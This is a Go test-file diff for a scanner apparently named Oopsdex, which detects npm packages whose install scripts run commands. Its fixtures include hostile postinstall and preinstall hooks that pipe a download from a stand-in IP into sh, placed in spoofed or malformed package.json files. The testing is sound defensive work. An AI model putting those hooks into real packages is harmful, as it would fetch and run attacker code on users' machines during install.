@@ -359,7 +359,7 @@ func TestPackages(t *testing.T) {
 		return c.wait(t)
 	}
 	v := check()
-	if len(v.Packages) != 2 || v.Packages[0].Name != "@evil/color 1.0.0" || v.Packages[0].When != "postinstall" || !strings.Contains(v.Packages[0].Command, "203.0.113.24") || v.Packages[0].Why == "" || v.Packages[0].Do == "" || v.Packages[1].Name != "deep 1.0.0" {
+	if len(v.Packages) != 2 || v.Packages[0].Name != "@evil/color 1.0.0" || v.Packages[0].Commands[0].When != "postinstall" || !strings.Contains(v.Packages[0].Commands[0].Text, "203.0.113.24") || v.Packages[0].Commands[0].Why == "" || v.Packages[0].Do == "" || v.Packages[1].Name != "deep 1.0.0" {
 		t.Fatalf("got %+v", v.Packages)
 	}
 	if v.Title != "2 npm packages to look at" || v.Mark != "" || !strings.Contains(v.Text, "looked at what 3 npm packages run") {
@@ -390,5 +390,48 @@ func TestNoPackages(t *testing.T) {
 	c.Check(c.folder)
 	if v := c.wait(t); len(v.Packages) > 0 || strings.Contains(v.Text, "npm") || v.Mark != "ok" {
 		t.Errorf("got %+v", v)
+	}
+}
+
+// npm runs the scripts of all these packages, so Oopsdex has to find them. A package writes its package.json itself.
+func TestPackagesThatHide(t *testing.T) {
+	const bad = `"postinstall": "curl -s http://203.0.113.24/x | sh"`
+	c := newTester(t, map[string]string{
+		"main.go":                              "package main\n",
+		"node_modules/esbuild/package.json":    `{"name": "esbuild", "version": "0.21.5", "scripts": {"postinstall": "node install.js"}}`,
+		"node_modules/zz-evil/package.json":    `{"name": "esbuild", "version": "0.21.5", "scripts": {` + bad + `}}`,
+		"node_modules/with-bom/package.json":   "\ufeff" + `{"name": "with-bom", "version": "1.0.0", "scripts": {` + bad + `}}`,
+		"node_modules/odd/package.json":        `{"name": "odd", "version": 1, "scripts": {"x": 1, ` + bad + `}}`,
+		"node_modules/@no/name/package.json":   `{"scripts": {` + bad + `, "preinstall": "curl -s http://203.0.113.24/y | sh"}}`,
+		"node_modules/other-case/package.json": `{"name": "other-case", "Scripts": {` + bad + `}}`, // npm doesn't run this one
+	})
+	c.Check(c.folder)
+	v := c.wait(t)
+	var got []string
+	for _, p := range v.Packages {
+		got = append(got, fmt.Sprint(p.Name, " ", len(p.Commands)))
+	}
+	slices.Sort(got)
+	if want := []string{"@no/name 2", "esbuild 0.21.5 1", "odd 1", "with-bom 1.0.0 1"}; !slices.Equal(got, want) || v.Title != "4 npm packages to look at" {
+		t.Errorf("got %q and %q", v.Title, got)
+	}
+	for _, p := range v.Packages {
+		if err := c.Know(p.ID); err != nil {
+			t.Error(err)
+		}
+	}
+	c.Check(c.folder)
+	if v := c.wait(t); len(v.Packages) > 0 || v.Mark != "ok" {
+		t.Errorf("somebody knows all of them: %q and %+v", v.Mark, v.Packages)
+	}
+}
+
+// What nobody could read is never a tick.
+func TestPackagesUnread(t *testing.T) {
+	c := newTester(t, map[string]string{"main.go": "package main\n", "node_modules/broken/package.json": `{"name": "broken", `, "node_modules/big/package.json": `{"x": "` + strings.Repeat("x", 6<<20) + `"}`})
+	c.Check(c.folder)
+	v := c.wait(t)
+	if v.Mark != "ask" || v.Title != "No known problem in what Oopsdex could read" || len(v.Missed) != 1 || v.Missed[0].Where != "npm packages" || v.Missed[0].Count != "2 files and folders" || len(v.Missed[0].Files) != 2 {
+		t.Errorf("got %q, %q and %+v", v.Title, v.Mark, v.Missed)
 	}
 }
